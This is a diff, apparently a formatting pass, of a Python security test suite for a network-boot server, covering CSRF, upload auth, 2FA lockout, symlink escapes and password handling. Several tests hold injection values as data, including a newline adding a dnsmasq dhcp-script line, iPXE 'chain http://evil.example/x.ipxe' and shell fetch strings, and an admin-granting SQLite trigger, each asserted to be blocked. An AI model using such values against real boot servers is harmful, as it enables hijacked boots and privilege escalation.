@@ -8,6 +8,7 @@ code that could be guessed without limit, symlinks in an unpacked ISO that
 nginx followed out of the boot root, and image status streams that held a
 database connection each until a few of them froze the console.
 """
+
 import asyncio
 import io
 import os
@@ -75,9 +76,12 @@ def _usernames():
 
 
 def _create_user(client, name, **headers):
-    return client.post("/users/create", headers=headers, follow_redirects=False,
-                       data={"username": name, "password": "SomePassword123",
-                             "role": "admin"})
+    return client.post(
+        "/users/create",
+        headers=headers,
+        follow_redirects=False,
+        data={"username": name, "password": "SomePassword123", "role": "admin"},
+    )
 
 
 def test_post_from_another_port_of_the_same_host_is_refused(client):
@@ -109,9 +113,12 @@ def test_bearer_token_post_without_session_still_works(client):
     db.commit()
     db.close()
     client.cookies.clear()
-    r = client.post("/users/create", follow_redirects=False,
-                    headers={"authorization": "Bearer " + "t" * 64},
-                    data={"username": "scripted", "password": "SomePassword123"})
+    r = client.post(
+        "/users/create",
+        follow_redirects=False,
+        headers={"authorization": "Bearer " + "t" * 64},
+        data={"username": "scripted", "password": "SomePassword123"},
+    )
     assert r.status_code == 303
     assert r.headers["location"] != "/login"
     assert "scripted" in _usernames()
@@ -126,9 +133,11 @@ def test_anonymous_upload_is_refused_before_the_body_is_read(client, monkeypatch
         return await original(self)
 
     monkeypatch.setattr(formparsers.MultiPartParser, "parse", spy)
-    r = client.post("/images/upload", follow_redirects=False,
-                    files={"file": ("a.iso", b"Z" * 2_000_000,
-                                    "application/octet-stream")})
+    r = client.post(
+        "/images/upload",
+        follow_redirects=False,
+        files={"file": ("a.iso", b"Z" * 2_000_000, "application/octet-stream")},
+    )
     assert r.status_code == 303
     assert r.headers["location"] == "/login"
     assert parsed == [], "the upload was parsed before the login check"
@@ -141,26 +150,38 @@ def test_backup_with_a_trigger_is_refused(tmp_path):
     path = _make_backup(tmp_path / "b.db")
     conn = sqlite3.connect(path)
     with conn:
-        conn.execute("CREATE TRIGGER keep_admin AFTER UPDATE ON users BEGIN "
-                     "UPDATE users SET role='admin'; END")
+        conn.execute(
+            "CREATE TRIGGER keep_admin AFTER UPDATE ON users BEGIN "
+            "UPDATE users SET role='admin'; END"
+        )
     conn.close()
     with pytest.raises(restore.RestoreError, match="trigger keep_admin"):
         restore.inspect_backup(path)
 
 
 def test_newline_in_a_setting_cannot_add_a_dnsmasq_directive():
-    conf = dnsmasq.build_config({
-        "server_ip": "10.0.0.5", "boot_interface": "eth0", "svc_dhcp": "1",
-        "svc_tftp": "1", "dhcp_mode": "full",
-        "dhcp_range_start": "10.0.0.100\ndhcp-script=/tmp/x",
-        "dhcp_range_end": "10.0.0.200", "dhcp_subnet_mask": "255.255.255.0",
-        "dhcp_gateway": "10.0.0.1", "dhcp_dns": "10.0.0.1"})
+    conf = dnsmasq.build_config(
+        {
+            "server_ip": "10.0.0.5",
+            "boot_interface": "eth0",
+            "svc_dhcp": "1",
+            "svc_tftp": "1",
+            "dhcp_mode": "full",
+            "dhcp_range_start": "10.0.0.100\ndhcp-script=/tmp/x",
+            "dhcp_range_end": "10.0.0.200",
+            "dhcp_subnet_mask": "255.255.255.0",
+            "dhcp_gateway": "10.0.0.1",
+            "dhcp_dns": "10.0.0.1",
+        }
+    )
     assert not any(line.startswith("dhcp-script") for line in conf.splitlines())
 
 
 def test_separator_words_cannot_add_ipxe_commands(client):
-    _seed_image(name="Foo ; chain http://evil.example/x.ipxe",
-                boot_args="quiet && shell fetch=${boot-url}/os/1/fs")
+    _seed_image(
+        name="Foo ; chain http://evil.example/x.ipxe",
+        boot_args="quiet && shell fetch=${boot-url}/os/1/fs",
+    )
     db = _session()
     try:
         menu = ipxe.render(db)
@@ -176,6 +197,7 @@ def test_separator_words_cannot_add_ipxe_commands(client):
 
 def test_newline_in_the_menu_title_stays_on_one_line(client):
     from app.store import set_setting
+
     db = _session()
     try:
         set_setting(db, "menu_title", "Beacon\nchain http://evil.example/x.ipxe")
@@ -191,8 +213,7 @@ def test_image_file_paths_stay_in_the_images_folder(stored):
     assert path.parent == app_config.IMAGE_DIR
 
 
-def test_deleting_a_restored_image_cannot_remove_other_files(client, tmp_path,
-                                                            monkeypatch):
+def test_deleting_a_restored_image_cannot_remove_other_files(client, tmp_path, monkeypatch):
     monkeypatch.setattr(app_config, "IMAGE_DIR", tmp_path / "images")
     (tmp_path / "images").mkdir()
     victim = tmp_path / "victim.txt"
@@ -228,14 +249,14 @@ def _seed_totp_admin():
 
 def _wrong_code(totp):
     # A code that isn't valid in any window the server accepts right now.
-    return next(c for c in ("000000", "111111", "222222", "333333")
-                if not totp.verify(c, valid_window=2))
+    return next(
+        c for c in ("000000", "111111", "222222", "333333") if not totp.verify(c, valid_window=2)
+    )
 
 
 def test_two_factor_step_locks_after_five_wrong_codes(client):
     totp = _seed_totp_admin()
-    r = client.post("/login", data={"username": "testadmin",
-                                    "password": "AdminPass123!"})
+    r = client.post("/login", data={"username": "testadmin", "password": "AdminPass123!"})
     assert r.status_code == 200  # followed to the code page
     wrong = _wrong_code(totp)
     for _ in range(5):
@@ -278,6 +299,7 @@ def test_unpacked_tree_drops_links_that_leave_it(tmp_path, monkeypatch):
         # Debian and Ubuntu ISOs link their name to the ISO root; those stay.
         os.symlink(".", dest / "debian")
         os.symlink("install.img", dest / "images" / "alias")
+
     monkeypatch.setattr(subprocess, "run", fake_bsdtar)
     image_svc._extract_tree(tmp_path / "a.iso", dest)
     assert not os.path.lexists(dest / "images" / "abs")
@@ -312,6 +334,7 @@ def _user(uid=1):
 
 def test_status_stream_returns_its_connection_before_streaming(monkeypatch):
     from app.routers import images as images_router
+
     monkeypatch.setattr(images_router, "_status_snapshot", lambda: [(1, "ready", None)])
     real_sleep = asyncio.sleep
     monkeypatch.setattr(asyncio, "sleep", lambda s: real_sleep(0))
@@ -322,6 +345,7 @@ def test_status_stream_returns_its_connection_before_streaming(monkeypatch):
         assert db.closed, "the sign-in session is still checked out"
         chunks = [c async for c in resp.body_iterator]
         return chunks
+
     chunks = asyncio.run(run())
     assert chunks == [": heartbeat\n\n"]
     assert images_router._sse_open == {}
@@ -329,8 +353,8 @@ def test_status_stream_returns_its_connection_before_streaming(monkeypatch):
 
 def test_status_streams_per_user_are_capped(monkeypatch):
     from app.routers import images as images_router
-    monkeypatch.setattr(images_router, "_sse_open",
-                        {1: images_router.SSE_MAX_PER_USER})
+
+    monkeypatch.setattr(images_router, "_sse_open", {1: images_router.SSE_MAX_PER_USER})
     resp = asyncio.run(images_router.images_sse(_FakeRequest(1), _user(1), _FakeDB()))
     assert resp.status_code == 429
     resp = asyncio.run(images_router.images_sse(_FakeRequest(0), _user(2), _FakeDB()))
@@ -343,6 +367,7 @@ def test_status_streams_per_user_are_capped(monkeypatch):
 def _first_admin(monkeypatch, caplog, env_password=""):
     """Run first-start admin creation on an empty user table."""
     from app.services import bootstrap
+
     monkeypatch.setattr(app_config, "ADMIN_PASSWORD", env_password)
     db = _session()
     try:
@@ -351,8 +376,7 @@ def _first_admin(monkeypatch, caplog, env_password=""):
         caplog.clear()
         with caplog.at_level("INFO", logger="beacon.bootstrap"):
             bootstrap._create_first_admin(db)
-        return db.scalars(select(User).where(
-            User.username == app_config.ADMIN_USER)).first()
+        return db.scalars(select(User).where(User.username == app_config.ADMIN_USER)).first()
     finally:
         db.close()
 
@@ -360,6 +384,7 @@ def _first_admin(monkeypatch, caplog, env_password=""):
 def test_generated_admin_password_goes_to_a_root_only_file(client, monkeypatch, caplog):
     from app.auth import verify_password
     from app.services import bootstrap
+
     admin = _first_admin(monkeypatch, caplog)
     path = bootstrap.initial_password_path()
     assert path.stat().st_mode & 0o777 == 0o600
@@ -371,6 +396,7 @@ def test_generated_admin_password_goes_to_a_root_only_file(client, monkeypatch, 
 
 def test_password_from_env_is_neither_logged_nor_saved(client, monkeypatch, caplog):
     from app.services import bootstrap
+
     bootstrap.initial_password_path().unlink(missing_ok=True)
     admin = _first_admin(monkeypatch, caplog, env_password="EnvPassword-123")
     assert admin is not None
@@ -386,28 +412,33 @@ def test_no_admin_is_made_when_the_password_cannot_be_saved(client, monkeypatch,
 
 def test_saved_password_is_removed_when_it_is_reset(client, monkeypatch, caplog):
     from app.services import bootstrap
+
     admin = _first_admin(monkeypatch, caplog)
     _login(client)
-    r = client.post(f"/users/{admin.id}/reset", follow_redirects=False,
-                    data={"password": "AnotherPassword123"})
+    r = client.post(
+        f"/users/{admin.id}/reset", follow_redirects=False, data={"password": "AnotherPassword123"}
+    )
     assert r.status_code == 303
     assert not bootstrap.initial_password_path().exists()
 
 
 def test_saved_password_survives_other_accounts_changes(client, monkeypatch, caplog):
     from app.services import bootstrap
+
     _first_admin(monkeypatch, caplog)
     _login(client)
     db = _session()
     me = db.scalars(select(User).where(User.username == "testadmin")).first().id
     db.close()
-    client.post(f"/users/{me}/reset", follow_redirects=False,
-                data={"password": "AnotherPassword123"})
+    client.post(
+        f"/users/{me}/reset", follow_redirects=False, data={"password": "AnotherPassword123"}
+    )
     assert bootstrap.initial_password_path().exists()
 
 
 def test_stale_saved_password_is_removed_on_start(client, monkeypatch, caplog):
     from app.services import bootstrap
+
     _first_admin(monkeypatch, caplog)
     path = bootstrap.initial_password_path()
     db = _session()
